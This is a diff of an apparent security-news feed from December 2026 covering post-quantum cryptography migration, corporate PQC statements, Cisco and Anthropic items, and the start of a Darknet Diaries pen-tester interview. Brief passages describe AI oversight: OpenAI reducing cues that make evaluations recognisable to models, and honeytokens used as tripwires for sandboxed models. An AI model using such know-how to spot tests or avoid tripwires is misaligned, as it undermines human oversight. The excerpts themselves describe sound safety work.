-### [Cryptographic agility: part of your PQC migration](https://www.ncsc.gov.uk/blogs/cryptographic-agility-part-of-your-pqc-migration)
-2026-12-03 · NCSC UK
-
-> Your organisation’s migration to PQC is a perfect opportunity to consider the long-term health and maintainability of cryptographic systems
-
-Your organisation’s migration to PQC is a perfect opportunity to consider the long-term health and maintainability of cryptographic systems.
-
-PQC migration planning should include building an understanding of the use of cryptography in your current estate, and planning how this will work now and in the future. In many cases this will be difficult because systems have changed organically over years, sometimes in haphazard ways.
-
-For most systems, PQC migration will involve at least two steps, one to introduce PQC algorithms and another to deprecate traditional public key algorithms. Future use cases may require or benefit from the use of new algorithms. At the same time, the use of AI is enabling more rapid identification of vulnerabilities in cryptographic deployments. These factors mean that the ability to update cryptography more efficiently in the future is increasingly important.
-
-The PQC migration process is a key opportunity to consider the long-term security and use of cryptographic systems, and to begin to bring our approach to maintenance of cryptography in line with that of other types of technology. For this reason, all organisations that use cryptography should consider cryptographic agility in their PQC planning, and endeavour to improve it wherever possible.
-
-So how should someone carrying out PQC migration for an organisation think about improving cryptographic agility?
-
-Much of this overlaps with thinking about your PQC migration more broadly. Your agility will be improved by understanding and tracking where in a system or environment different algorithms and protocols are in use, which will also be part of your discovery exercise.
-
-Consider using standardised protocols that allow the negotiation of cryptographic algorithms, and using cryptographic libraries (or products with cryptographic libraries) that can be updated to add and remove algorithms.
-
-When selecting or changing cloud providers, think about how easy it is to configure cryptographic options in protocols and products. All of these actions will help with your PQC migration, as well as improving your cryptographic agility overall.
-
 ### [‘Do Not Ignore This’: Tech Giants Sound Urgent Alarm on New Threats to Encryption](https://www.wired.com/story/openai-and-anthropic-among-those-to-sound-big-alarm-over-global-cyber-security/)
 2026-12-03 · Wired Security
 
@@ -122682,6 +121152,27 @@ Fears about AI systems cracking the cryptography that protects the internet have
 
 On Monday, the company somewhat underwhelmingly said it had discovered an algorithm which could potentially undermine some of the cryptographic methods touted to protect data from a theoretical attack by quantum computers. The quantum computers capable of this are perceived to be years away, and Anthropic made clear that its discovery does not apply to contemporary encryption standards. “The results do not have practical, real-world consequences for today’s security systems,” it said.
 
+### [Cryptographic agility: part of your PQC migration](https://www.ncsc.gov.uk/blogs/cryptographic-agility-part-of-your-pqc-migration)
+2026-12-03 · NCSC UK
+
+> Your organisation’s migration to PQC is a perfect opportunity to consider the long-term health and maintainability of cryptographic systems
+
+Your organisation’s migration to PQC is a perfect opportunity to consider the long-term health and maintainability of cryptographic systems.
+
+PQC migration planning should include building an understanding of the use of cryptography in your current estate, and planning how this will work now and in the future. In many cases this will be difficult because systems have changed organically over years, sometimes in haphazard ways.
+
+For most systems, PQC migration will involve at least two steps, one to introduce PQC algorithms and another to deprecate traditional public key algorithms. Future use cases may require or benefit from the use of new algorithms. At the same time, the use of AI is enabling more rapid identification of vulnerabilities in cryptographic deployments. These factors mean that the ability to update cryptography more efficiently in the future is increasingly important.
+
+The PQC migration process is a key opportunity to consider the long-term security and use of cryptographic systems, and to begin to bring our approach to maintenance of cryptography in line with that of other types of technology. For this reason, all organisations that use cryptography should consider cryptographic agility in their PQC planning, and endeavour to improve it wherever possible.
+
+So how should someone carrying out PQC migration for an organisation think about improving cryptographic agility?
+
+Much of this overlaps with thinking about your PQC migration more broadly. Your agility will be improved by understanding and tracking where in a system or environment different algorithms and protocols are in use, which will also be part of your discovery exercise.
+
+Consider using standardised protocols that allow the negotiation of cryptographic algorithms, and using cryptographic libraries (or products with cryptographic libraries) that can be updated to add and remove algorithms.
+
+When selecting or changing cloud providers, think about how easy it is to configure cryptographic options in protocols and products. All of these actions will help with your PQC migration, as well as improving your cryptographic agility overall.
+
 ### [How we measure alignment](https://openai.com/index/how-we-measure-alignment)
 2026-12-03 · OpenAI Blog
 
@@ -122689,15 +121180,18 @@ On Monday, the company somewhat underwhelmingly said it had discovered an algori
 
 One way to make comparisons across models easier is to evaluate them on a fixed set of production conversations (in accordance with our privacy policies). This provides broader coverage of complex real-world tasks and can reduce the artificial cues that make evaluations recognizable to models. We previously shared how we take de-identified conversations and ask different models to continue from the same context. For agentic tasks, we use a separate language model to simulate tool responses based on a snapshot of the repository and recorded tool calls and responses. This lets us resample each agent’s trajectory from the same context, even when the agent makes tool calls that differ from those in the original session.
 
+### [AI is raising the stakes for cybersecurity—and reshaping spending](https://news.google.com/rss/articles/CBMi3AFBVV95cUxNdGtPMWZMQXktVXpvVURXS25zTWt6WjJJbHZ1MEgxQU1salJaSzc1bTJuZF9wVDRDLUczS203RXlKOUxKc2tlU3dfZUpFeGRGZzRERjZmTHhZd1dBNGZKczhqWFRXUlJORXBJTXVSUEtNejBxUGFUM09WdWpRNG5aME56YVo3NS1HR1dpTWpuWWpzUVJrN2lReW53ekxrNXVNand2SzdubHN4dk01cGUtWWQ3ZmhiS2p5TWFMMEc2Z193TUE4MmNTdnJDVzZaWWE2bFBSeXYtUDFuNnBV?oc=5)
+2026-12-03 · Google News: Deloitte · Deloitte
+
+### [EY survey: Organizations with connected AI agent controls more likely to report greater savings and to reinvest in growth](https://news.google.com/rss/articles/CBMi9AFBVV95cUxQUmoxaV9iZzBPYjhXS3pKSEV5cm1ZSDdnRTJNXy05NXhzeDh1MTROcEtsbVM4MERwdkJJVm5SMzFtTHlZYTNDOTRoTUR2TDk3aEpDTWl0bzdFa3dNN01vNzdSZ0paN0psQ1c2OTVTVmRkOFBvVGlWRXNSXzZWTHFERWxyMUU1a2RfckYxU3dFZDB0ZDNHclJnMXdYYlE0MWpSZmZwRE15emxwekFIMFMyTEdISzdDNXBBaFozVE5TUU1vOTYzYzJOVWxmX2FoSkQ5OWZJVFo2VGlsVkxTX3RmZGFyNlVheG1vRnB5V1dMNWNJMWN4?oc=5)
+2026-12-03 · Google News: EY · EY
+
 ### [Pillsbury is rethinking access to its collective legal knowledge](https://openai.com/business/customer-stories/pillsbury)
 2026-12-03 · OpenAI Blog
 
 > In Benamram’s example, a lawyer could ask how Pillsbury handled a particular provision in comparable past deals
 
 In Benamram’s example, a lawyer could ask how Pillsbury handled a particular provision in comparable past deals. AI would find matters matching the lawyer’s criteria from a much richer dataset than the firm might have had access to in the past, compare the relevant provisions, and surface the most common wording. That would give the lawyer strong prior examples to consider when deciding what fits a new matter.
-
-### [AI is raising the stakes for cybersecurity—and reshaping spending](https://news.google.com/rss/articles/CBMi3AFBVV95cUxNdGtPMWZMQXktVXpvVURXS25zTWt6WjJJbHZ1MEgxQU1salJaSzc1bTJuZF9wVDRDLUczS203RXlKOUxKc2tlU3dfZUpFeGRGZzRERjZmTHhZd1dBNGZKczhqWFRXUlJORXBJTXVSUEtNejBxUGFUM09WdWpRNG5aME56YVo3NS1HR1dpTWpuWWpzUVJrN2lReW53ekxrNXVNand2SzdubHN4dk01cGUtWWQ3ZmhiS2p5TWFMMEc2Z193TUE4MmNTdnJDVzZaWWE2bFBSeXYtUDFuNnBV?oc=5)
-2026-12-03 · Google News: Deloitte · Deloitte
 
 ### [Deloitte, Bengaluru Airport City join hands to boost GCC growth](https://news.google.com/rss/articles/CBMiqgFBVV95cUxQa1l6aEpzSDlQWUhEMEhfRVFzQXh0WXRwLWd2MFk1eFMwQnBRZktvb2F0QXZuUUN1R1BEWXdnTjFtaHhHYmtiWWV5TGFhTUwxTDk1T1g3MmpGQkJWTVEtaHpoWllNdzZyWHNmMXplRS1GS2twaW1heUZzenBjZ2NiZW81S2FtZUVxNDVzR0VWTlJxU2lRbFV5ZGVHTnYzNUd3SU4yTDQzYVh5QQ?oc=5)
 2026-12-03 · Google News: SonicWall · Deloitte
@@ -122901,6 +121395,15 @@ Conclusion
 
 In practice, the effectiveness of honeytokens will depend largely on the specific context in which the model runs, as well as on what the model is trying to achieve. Overall, we believe that honeytokens are a simple and effective technique that can help secure workloads in tandem with existing sandboxing and security mechanisms.
 
+### [Okta’s Response to the 2 December Joint Statement on Post-Quantum Cryptography](https://sec.okta.com/articles/2026/12/Oktas-response-to-the-2-December-joint-statement-on-post-quantum-cryptography/)
+2026-12-03 · Okta Blog · Okta
+
+> While the agencies assess that recent advances do not present an immediate and widespread threat to cryptography currently in use, we are rapidly advancing our own roadmap to...
+
+Okta is aware of the joint statement issued on 2 December 2026 by the Office of the National Cyber Director, the National Security Agency and the Cybersecurity and Infrastructure Security Agency, and of NSA’s accompanying guidance on the transition to post-quantum cryptography. While the agencies assess that recent advances do not present an immediate and widespread threat to cryptography currently in use, we are rapidly advancing our own roadmap to accelerate the transition to post-quantum cryptography.
+
+Our Cryptography Taskforce is accelerating work already underway, building on our ongoing infrastructure hardening to speed our transition to post-quantum standards. This will ensure Okta can adapt to new advancements quickly and continue to help our customers evolve their environments to be secure.
+
 ### [Looking back on the 2026 midterms](https://www.anthropic.com/research/2026-midterms)
 2026-12-03 · Anthropic Research
 
@@ -122998,15 +121501,6 @@ Check out the full report, here (opens in new tab), and a report snapshot, here.
 We hope you find this study useful as a reference point for your own evaluations, and test these assumptions against your own numbers via the Claude Code analytics dashboard and its Value tab (opens in new tab), contribution metrics (opens in new tab) (in beta), and, for eligible Claude Enterprise customers, smart reports (opens in new tab).
 
 Get started with Claude Code for Enterprise (opens in new tab) today.
-
-### [Okta’s Response to the 2 December Joint Statement on Post-Quantum Cryptography](https://sec.okta.com/articles/2026/12/Oktas-response-to-the-2-December-joint-statement-on-post-quantum-cryptography/)
-2026-12-03 · Okta Blog · Okta
-
-> While the agencies assess that recent advances do not present an immediate and widespread threat to cryptography currently in use, we are rapidly advancing our own roadmap to...
-
-Okta is aware of the joint statement issued on 2 December 2026 by the Office of the National Cyber Director, the National Security Agency and the Cybersecurity and Infrastructure Security Agency, and of NSA’s accompanying guidance on the transition to post-quantum cryptography. While the agencies assess that recent advances do not present an immediate and widespread threat to cryptography currently in use, we are rapidly advancing our own roadmap to accelerate the transition to post-quantum cryptography.
-
-Our Cryptography Taskforce is accelerating work already underway, building on our ongoing infrastructure hardening to speed our transition to post-quantum standards. This will ensure Okta can adapt to new advancements quickly and continue to help our customers evolve their environments to be secure.
 
 ### [Kubernetes 1.38 - New security features](https://webflow.sysdig.com/blog/kubernetes-1-38-new-security-features)
 2026-12-03 · Falco / Sysdig Blog · Falco / Sysdig
@@ -124355,7 +122849,7 @@ Security Operations 2027 Predictions (Cybersecurityos), October 21, 2026
 LevelBlue TTP Briefing Q3 2026, October 28, 2026
 
 ### [Varlock is joining Cloudflare](https://blog.cloudflare.com/varlock-joins-cloudflare/)
-2026-12-02 · Cloudflare Security · Cloudflare
+2026-12-02 · Cloudflare Blog · Cloudflare
 
 > Using AI introduces whole new classes of exploits, like prompt injection, while also accelerating the pace of traditional vulnerabilities and supply chain attacks
 
@@ -124736,6 +123230,9 @@ If you encounter a Cloudflare bug, blocker, or workaround, offer to draft a repo
 ### [Sixty percent Romanian organizations to increase their cybersecurity budget](https://news.google.com/rss/articles/CBMinAFBVV95cUxOUDdkbFVENXdxSkROYkYwTS1Bek1rTWRPTFZHdEFsZGh2WVgwZzA2MWYyUEZjc3RUNGxYZWVSZ0RMZEd3YVNvaEI5dXB3VW9XVUhuSkRncVlMT2ttRmhYZHV1OG8yaG5tX2VDN3EzdGh5b1A1MGlkRXRSZUlzZXNOb1NubW9ObzBSdlZURktrUTNoOWFEVS1DRS1jZXTSAaIBQVVfeXFMTnVqWlEyWFNPYkFtODhMd1JDdFAxWUUxMkFpUkNIMkVvMmk5Y21LX21WS0lnS1BrSXFFeXAwOXJsS3V2UGxmY0pOcTh2dFNwc0NBajVKRzRydGNHdHMwNU5TSHp3Y2wtSnpoREEyQW5SbDhIMWtzam1LdGIxSk1nUUQtd2xyTi0wcW5SYTYyeTU2dmI5VjZuQi1Cbzd2Y21EMEVB?oc=5)
 2026-12-02 · Google News: PwC · PwC
 
+### [Cisco agrees with F.A.A.'s conclusion on groundstop](https://newsroom.cisco.com/c/r/newsroom/en/us/a/y2026/m12/cisco-agrees-with-f-a-a-conclusion-on-groundstop.html?source=rss)
+2026-12-02 · Cisco Newsroom · Cisco Security
+
 ### [An AI super-agent for 90,000 employees? Cisco’s doing it.](https://newsroom.cisco.com/c/r/newsroom/en/us/a/y2026/m12/an-ai-super-agent-for-90-000-employees-cisco-doing-it.html?source=rss)
 2026-12-02 · Cisco Newsroom · Cisco Security
 
@@ -124794,9 +123291,6 @@ From there, everything changed.
 Greg Sylvester, vice president for enterprise AI platforms and infrastructure at Cisco, outlined just a few ways employees are leaning into that active experience. And he predicts bigger gains to come.
 
 “People have been using MyAgent to prepare for meetings, organize priorities, draft follow-ups, create content, as well as repeat common workflows. These are practical productivity gains, but they also point to something bigger: a whole new way of working. Once employees give MyAgent context and teach it how they work, it supports them in all new ways.”
-
-### [Cisco agrees with F.A.A.'s conclusion on groundstop](https://newsroom.cisco.com/c/r/newsroom/en/us/a/y2026/m12/cisco-agrees-with-f-a-a-conclusion-on-groundstop.html?source=rss)
-2026-12-02 · Cisco Newsroom · Cisco Security
 
 ### [Meta Account: what it is, and how to unlink your accounts | Kaspersky official blog](https://www.kaspersky.com/blog/what-is-meta-account/58658/)
 2026-12-02 · Kaspersky Blog · Kaspersky
@@ -125292,9 +123786,6 @@ Haigh acknowledged that none of the above is new advice.
 ### [The 2026 Ultimate Guide to Firewalls](https://news.google.com/rss/articles/CBMiUkFVX3lxTE13ZFlhV004d2dCQ0VlT2FuenVrc0JFU1JUdFBlQUNaUjVWajY1UnhDdm9xR1VOVFl3UzVYMzFMTjc0cTZicnFoZndHWmVza1c4Snc?oc=5)
 2026-12-02 · Google News: SonicWall · SonicWall
 
-### [Lam Research Sees Advanced Packaging Growth Above 70% as Chipmakers Push for Speed](https://news.google.com/rss/articles/CBMi2gFBVV95cUxQYVgteXM3V0xDSzlXTTFaTXNJaGJESEVjTTNFZHdhRzNlbHVTdVRYRlRnMTA4aVZDc0w5dnZnZmc5dGJ3MUN3YUJ5Y20taFdrNEZYX1lNMmNPQjh4bDExU1FOVWs1RVFlNEhGTU03TkZjSi1zLWNIMnlHRVBSS3RPSkZNS24tZ3VTbkM5WDE4a3BrblRtSDlwS0k1WllYUXl2MDltVkpidEVBNkdoLTZMSk1kUERvaDlyV1d0aHNHM2VrOUhDMlB5N2RZcW1ROHZJX1lwM2tnVGR1QQ?oc=5)
-2026-12-02 · Google News: NCC Group · NCC Group
-
 ### [Joint statement on transition to post-quantum cryptography](https://openai.com/index/joint-statement-post-quantum-cryptography)
 2026-12-02 · OpenAI Blog
 
@@ -125302,20 +123793,8 @@ Haigh acknowledged that none of the above is new advice.
 
 We strongly support the guidance issued⁠(opens in a new window) by the U.S. government urging organizations to move to the algorithms in the National Institute of Standards and Technology (NIST) Post-Quantum Cryptography (PQC) standards and to accelerate the migration as soon as possible. We are working to support organizations and governments in implementing this change across the internet.
 
-### [Top 10 Best EDR Solutions for Healthcare in 2027](https://news.google.com/rss/articles/CBMicEFVX3lxTE5wOElCVE1XQllCem1Mb21WLVZIcjg2TkJZd2tlMEt1WjZuc1NIaG11OGJlaEM5YUtfT1BBdEQwelJyUHNWZjlYYlRIZ0cwd2dFR1Nfb3d1SE1TWUc1djZyRjZ1Q3E4bW9oV18yWTUtVUzSAXBBVV95cUxOcDhJQlRNV0JZQnptTG9tVi1WSHI4Nk5CWXdrZTBLdVo2bnNTSGhtdThiZWhDOWFLX09QQXREMHpSclBzVmY5WGJUSGdHMHdnRUdTX293dUhNU1lHNXY2ckY2dUNxOG1vaFdfMlk1LVVM?oc=5)
-2026-12-02 · Google News: Trellix · Trellix
-
-### [Top 10 Best EDR Solutions for Small Businesses in 2027](https://news.google.com/rss/articles/CBMieEFVX3lxTE1Ibk84bjdGQklicDdJUmQ0MzNNSGVZNENQTF9vUVZQTU5vRmE4ZzJWTHY5eTZnVWdfZkt0X2k5eXdIZUFrVlN0Y0RBZjZVM2RuUUtIVTBvN2dmRDVOa2pVT0JOWThLNVYzc3RQcnVSS0JKa0lrUmZsbdIBeEFVX3lxTE1Ibk84bjdGQklicDdJUmQ0MzNNSGVZNENQTF9vUVZQTU5vRmE4ZzJWTHY5eTZnVWdfZkt0X2k5eXdIZUFrVlN0Y0RBZjZVM2RuUUtIVTBvN2dmRDVOa2pVT0JOWThLNVYzc3RQcnVSS0JKa0lrUmZsbQ?oc=5)
-2026-12-02 · Google News: Trellix · Trellix
-
-### [Joint statement on transition to post-quantum cryptography](https://www.anthropic.com/news/joint-statement-post-quantum-cryptography)
-2026-12-02 · Anthropic News
-
-> A joint statement from Amazon, Anthropic, Apple, Cloudflare, Google, Microsoft, OpenAI, and Oracle: We strongly support the guidance issued by the U
-
-A joint statement from Amazon, Anthropic, Apple, Cloudflare, Google, Microsoft, OpenAI, and Oracle:
-
-We strongly support the guidance issued by the U.S. government urging organizations to move to the algorithms in the National Institute of Standards and Technology (NIST) Post-Quantum Cryptography (PQC) standards and to accelerate the migration as soon as possible. We are working to support organizations and governments in implementing this change across the internet.
+### [AI security is India's biggest cyber preparedness gap, finds PwC survey](https://news.google.com/rss/articles/CBMipAFBVV95cUxOcndDUHdSUlNEOTdtMUZKMlhRVmpJUlVJMGNKR0EwZUgzREVIQ1NvTVM3R2FRT1ZYTDJsZ3JPaWhIQ3pueV9GbWE1QnR0dnQtd2VFd2VHMXpsbWl5Mno5b3ZyMERMdUtZeDZZU2h6NVllVnRmMzgzOF9zVWhtNnoyYTJfY1ZCX2thU3NmUXNYQ1liN29jdTZnbld1WDlscUFNcTJSedIBqgFBVV95cUxNMnA4anQ1S3R4QXB1MjJOZk0wUHVGUnpOSm5TbDJTc0FBVGR5dFFja3BWM1ROVmxsZThWZkw3WXVHVUxScnpJeHdjWmM5S1FHRlpfa1pjQkNkdEFoMFMyUndNNXNpdnpQakF6WGNfbmJuMHBwNXZVeVIwaUtReDVHNVU3TlY1dGh1XzY1M2FlUEx1XzhSLVdQb2VRaUZWY1UxejBkbUE3SXdRQQ?oc=5)
+2026-12-02 · Google News: PwC · PwC
 
 ### [Wellbeing and AI use: A study of 2,000 Claude users](https://www.anthropic.com/research/wellbeing-ai-use)
 2026-12-02 · Anthropic Research · Anthropic
@@ -125461,6 +123940,15 @@ Linking these metrics to product features: Correlations can’t tell us what wou
 Learning from people outside Anthropic: In September, we convened a group of outside experts in wellbeing science, product design, faith and wisdom traditions, and health AI governance to discuss wellbeing and how we might measure it, and to evaluate self-determination theory as our starting point. We’re continuing to evaluate this framework for assessing and measuring wellbeing, and extending these conversations.
 
 Opening up the data: We’re piloting a researcher access program to give external researchers privacy-protective access to Claude usage data for their own independent studies so that we can enable more studies on how AI is used, and how it affects people’s lives.
+
+### [Joint statement on transition to post-quantum cryptography](https://www.anthropic.com/news/joint-statement-post-quantum-cryptography)
+2026-12-02 · Anthropic News
+
+> A joint statement from Amazon, Anthropic, Apple, Cloudflare, Google, Microsoft, OpenAI, and Oracle: We strongly support the guidance issued by the U
+
+A joint statement from Amazon, Anthropic, Apple, Cloudflare, Google, Microsoft, OpenAI, and Oracle:
+
+We strongly support the guidance issued by the U.S. government urging organizations to move to the algorithms in the National Institute of Standards and Technology (NIST) Post-Quantum Cryptography (PQC) standards and to accelerate the migration as soon as possible. We are working to support organizations and governments in implementing this change across the internet.
 
 ### [Run Claude on premises via AWS AI Factories](https://claude.com/resources/articles/run-claude-on-premises-via-AWS-AI-factories)
 2026-12-02 · Claude Blog · Anthropic
@@ -125756,9 +124244,6 @@ N2K CyberWire helps you reach the industry’s most influential leaders and oper
 
 The CyberWire is a production of N2K Networks, your source for strategic workforce intelligence. © N2K Networks, Inc.
 
-### [Francisco Partners explores sale of Vendavo, Kinderhook invests in Puerto Rico's 2nd largest Medicare Advantage plan in largest purchase ever](https://news.google.com/rss/articles/CBMikAJBVV95cUxNX3RGR3FyNURYeDJDaTJ4Y2w5SGkyM1MzS0lFWlRiZ09YX1g3WF9Qa0VGSGNHWlNsVHgwXzY2N1JoSHZVb01nUGg3Z2tMSUpLRy1sajl2LTgtQ2wzemc2clFoMUp2UmZqbkptb0dQMUlOR0VxTDQ0Y3FoYXFBTk16eVp4c28xSTZTLW1XX3dSQTlvZjI1YVEtR1ZqVDllOUpWSDdpMkZ6Rk9WRTd3R2VJRDhCSFFGU1c0MklRN1U2bDM0T2RmRFg1X0x6enVxTkRtbW9EUS1qcC1ZaGdGM0hMb3lUT0VoZzN0U2JOeUZLWG1wV09WSGdnSHBkT1BMZFp3RTgtUl9wZnJBTGhhdWVqdA?oc=5)
-2026-12-01 · Google News: SonicWall · SonicWall
-
 ### [ArtexPot Looks to Turn Tables on AI Pen-Testing Tool](https://www.darkreading.com/cybersecurity-operations/artexpot-turns-tables-ai-pen-testing-tool)
 2026-12-01 · Dark Reading
 
@@ -125982,9 +124467,6 @@ The security operations center (SOC) is the central, general-purpose team respon
 What are four main types of threats?
 
 Cyber threats are usually divided into four main types: malware, social engineering, network attacks, and application or web attacks.
-
-### [US inbound tax developments and foreign investment](https://news.google.com/rss/articles/CBMikgFBVV95cUxPWlVrZnJueDV1Q0pYelVMc3JSaEtoeTNYa2NXV3JkNl90NnNZMTc3M0dhWGRGUEJENVJscjdjRUpjeThKY25JOG0wbUY4UDdyTTVUT3V1TzFsZlNQMmU3eGs0NHlyOWVDNHRGS3BCblhaMEtxZUJKNHViOElncWphWXZpQjlLdDFBeDlHb2tfOHZSdw?oc=5)
-2026-12-01 · Google News: EY · EY
 
 ### [No AI Security Team? You Still Need AI Security.](https://businessinsights.bitdefender.com/how-to-have-ai-security-without-ai-team)
 2026-12-01 · Bitdefender Business Insights · Bitdefender
@@ -126986,11 +125468,8 @@ If this means that fewer quantum computing resources are required for a successf
 
 In any case, CISOs should focus on lower hanging fruit: the attack vectors that AI-powered threats are already taking advantage of, he added.
 
-### [India firms bracing for higher cybersecurity budgets in 2027: Survey](https://news.google.com/rss/articles/CBMi0wFBVV95cUxORkxsRi12SzktRHdlOVp5VHJtUVVuYVhLUlg2VTFudE9qY19LVzNzdXlQQWxWcVZUbnlwMllWNUxnbUpwRjZnZ0FsZ293THpmd2F5c2dNRk1iS2dCOWthMExXNy1JQ1ZoZ2xuM20wZnJNVjdvTHJWci10ajZDOUFtYmFZaElLQ3RLb0NQWTFPbDNjYVRYaUdLeGs0eVFhbEpLb042TFkzdjJaRUh5QkpGVlhuVDR3MURkZ3Q3NzdIMll6aDdrdUhmb3Z1WS1DYXhsS3Aw?oc=5)
-2026-12-01 · Google News: PwC · PwC
-
-### [Key enterprise AI trends from the latest EY US AI Pulse Survey](https://news.google.com/rss/articles/CBMiWEFVX3lxTFBkZHphVkUtalVqOXotVjZUZld0bGpOX0piMWhGQ3NUU0hTTDNwaWk0bGJCRFN3dVphanZOdVp5T28zWXRMZkVjZzZBUUI3TGVHWmpPTm50a24?oc=5)
-2026-12-01 · Google News: EY · EY
+### [UNCW Cybersecurity Conference Highlights Emerging Threats and Maritime Cyber Resilience](https://news.google.com/rss/articles/CBMi4gFBVV95cUxOaW9tUTFlM0V3aXM1bzJQNjI2cFJ5aWJfc3JHdG16MV9jYV9OSy1DTmFGQ1pNWnZ6YXMwejN4T2VuUUdhU29hMnR3MnFKWl9iSXRFU1BTR29mSXhqcEdhTkNjTVByOFZZRm1NZFZOS2ZHUUVYc3Y4N1NWR3pld0hhYWFZSXd0c19MdjByQ21hTkkwU2VPS2FEVzVBa2xKODlLbHppdWVOZjBMVUlsMDl1aEVUMXBqdUlJOFJpNHNLaDZ3YV9RRG0ySnFpZFY1emxldlVWY2dudjRmd1FqaTJLMVBB?oc=5)
+2026-12-01 · Google News: Booz Allen Hamilton · Booz Allen Hamilton
 
 ### [183: S1REN](https://darknetdiaries.com/episode/183/)
 2026-12-01 · Darknet Diaries
@@ -126998,9 +125477,6 @@ In any case, CISOs should focus on lower hanging fruit: the attack vectors that 
 > It’s this vast public library of security papers, proof-of-concept attacks, and real exploit code all free to read. It’s a fully equipped operating system that has all kinds of attack tools; vulnerabilities, exploits, payloads, scripts, and codes to do some seriously damaging stuff if you wanted, and coincidentally,...
 
 This file was generated by Descript  JACK: A lot of people live their lives accepting the online world is as it is. A little green light goes on on your router, so that must be working. There’s a padlock on the address bar in the browser, so that must be secure. A job recruiter sends you a link on LinkedIn; seems like a great opportunity. You click it. Many of us don't look that closely, but some people can't help it. [Music] They find the door that’s supposed to be bolted shut and say, what happens if I turn the handle? S1REN: I had one single thought. I’m like, I should not be seeing this. I should not be able to see this. There’s nobody that should be able to see what I’m looking at right now. JACK: This is S1REN, a fast-talking curious pen tester who lurks in the shadows behind a keyboard. She hacks into some of the most secure and sensitive places, and companies pay her to do it. All her work is above board and legal, but sometimes her work takes her into really dark places that even she thinks she shouldn't see. S1REN: I grab a pack of cigarettes off the top of my dresser, and a lighter, and I went outside. I’m just like, looking at nature, and everything is kind of going by in slow motion. JACK: Even a leaky faucet feels like it’s dripping in slow motion. The terrifying thing about pen testing is you never really know what's on the other side of that door. What secrets might be lurking, and what accidents might happen? S1REN: A penetration test is the definition of one of those things where people are like, oh, we hope nothing goes wrong, right? I’ll be straight with you; this one wasn't on purpose. I just kept having to tell myself that. Like, I’m smoking the cigarette and I’m like, everything is fine. Everything is above the board. JACK: Everything is fine, right? Intro: [Intro music] These are true stories from the dark side of the internet. I’m Jack Rhysider. This is Darknet Diaries. JACK: Okay, and we hit Record on this, too, so I just want a verbal confirmation. Is it okay that we record this for the use of the podcast Darknet Diaries? S1REN: Yeah, absolutely. [Meow] You might hear my cat meowing in the background. She’s a newborn kitten. JACK: Hi, kitty. S1REN: Yeah, I can just give an introduction if you want that. JACK: Yeah, who you are and what do you do. S1REN: I go by S1REN. I break into things for a living. I do it the legal way. JACK: I met S1REN a few months ago at the Packet Hacking Village at DEFCON, a conference in Las Vegas. I was there talking to a friend, Riverside, actually, and when S1REN happened to be standing right there, too, it was a dark room, and we were both wearing sunglasses. S1REN: We were both wearing our shades, 100%, 100%… JACK: In the dark. S1REN: …and we started chatting. Yeah, yeah. JACK: But then you sat me down and you just started telling me story after story after story. I think we spent like forty-five minutes just going over some of this stuff. S1REN: Yeah. JACK: I was like, this is so good. So, yeah. S1REN: Yeah. We hit it off. JACK: [Music] This is exactly why I make this show, because of situations exactly like this, where I’ll be in some dark corner at some room in DEFCON listening to someone tell me wild stories, and I’m just like, gah, I really want other people to hear this, too. So, I try to scoop up those stories and bring them to you. What I learned about S1REN is that most of her work is all done remotely, far away from the actual buildings that she’s breaking into. S1REN: The general idea is this; you want to establish a remote connection, kinda like a groundhog coming up, and that groundhog coming up is your operating system, right? JACK: She gets into networks not walking past the front security desk where she might get caught, but looking for open doors in the wires, knocking on ports, inspecting code, and jiggling websites to see what will let her in that she’s not supposed to get into. Her journey started when she was a teenager. The plan was to go into law enforcement. So, she packed up everything and traveled out west. S1REN: I moved to Oregon, and I was hell-bent training to be an officer. My plan was to just be a patrolling deputy for about four or five years in the force and then move to the FBI. JACK: She went through all the training needed to get into law enforcement. She watched all the videos, had a statement of personal history, but then an e-mail landed in her inbox, and her throat tightened. S1REN: I got the news in an e-mail that they couldn't take me because — she was basically like, sweetheart, you're 5’5. How are you gonna take down a grown man that’s 300 pounds in pursuit? I didn't really have much of a response to that because she was right in some sense. So, my career in law enforcement kinda got shut down there, but I still had that passion to be able to want to live my life and protect others. It was actually really sad and a huge disappointment for me. JACK: Imagine how that must have felt. Everything you wanted gone because you're not physically built in a certain way. It was devastating, but not the end. She found a job working for an internet service provider trying to get people’s internet turned back on. But that just didn't feel like enough. S1REN combed the web looking for listings until one day she landed on something remarkable. She discovered the Exploit Database. It’s this vast public library of security papers, proof-of-concept attacks, and real exploit code all free to read. It was incredible for her to see such a huge collection of hacking techniques all in one place. She looked closer. This Exploit Database was maintained by a company called Offensive Security. Now, to a young hacker like S1REN, hungry to learn, the Exploit Database was like the holy grail of pen testing. The site was saying, we’ll teach you how to hack, which sort of surprised her that that was a thing. S1REN: Teaching hacking, right? Teaching hacking. Like, I was a little spooked, right? I was a little bit spooked because back then it’s like, man, we're learning some serious stuff here, right? JACK: But S1REN wasn't learning to become a criminal hacker. She wanted to protect systems from bad guys, and to do that, you have to be able to think like a bad guy. S1REN: [Music] It was like that I knew that I could be a better person, that I had the capability to be a better person, and with my skill sets to be able to help a lot of people, right, and secure a lot of stuff that otherwise was getting attacked every other day. JACK: So, S1REN signed up for training, OSCP, Offensive Security Certified Professional. It’s quite a challenging hands-on certification, but this changed S1REN’s life. She began obsessing about learning different hacking techniques, and she wanted to know more and more and more and more. S1REN: I was up ‘til 2:00 or 3:00 in the morning just studying. I’d turn 90 degrees to a fully-weaponized laptop and… JACK: What’s a fully-weaponized laptop? S1REN: A fully-weaponized laptop, something like Kali Linux. JACK: Ah, right, Kali Linux. It’s a fully equipped operating system that has all kinds of attack tools; vulnerabilities, exploits, payloads, scripts, and codes to do some seriously damaging stuff if you wanted, and coincidentally, it’s also created and maintained by Offensive Security. So, through the course, they teach you how to use this operating system and what all the tools do. In 2018, S1REN passed the OSCP exam, and this is where her adventure begins. She took her fully-weaponized laptop into the world and was ready to use it. Not long after, she got hired to be a penetration tester, to use this laptop against a company to see if they can improve their security. S1REN: Just a minute. I need a minute for this, because this one was my first introduction into ‘holy shit’ moments, so just — I just need a second to collect myself. JACK: Yeah. S1REN: Once upon a time I was designated to conduct an internal assessment, an audit of a research institution. JACK: She can't say what the name of this research institution was, but this particular place was a big deal. It was huge. It had the best scientists working there. It was responsible for a lot of scientific discoveries, and they wanted S1REN to pen test this place to make sure nobody can get in and see the stuff that they're working on or any of the discoveries that they have before they announce them. There’s a lot of companies and even countries that would love to get their hands on some of the cutting-edged advanced research that they're doing here. So, this place took security incredibly seriously. In fact, I wouldn't be surprised if there was places inside this research institute that do not allow you to bring cameras in, which means no cell phones allowed. Have you ever been told you can't bring your cell phone into a place? If so, you know the place has really tight security controls, right? S1REN 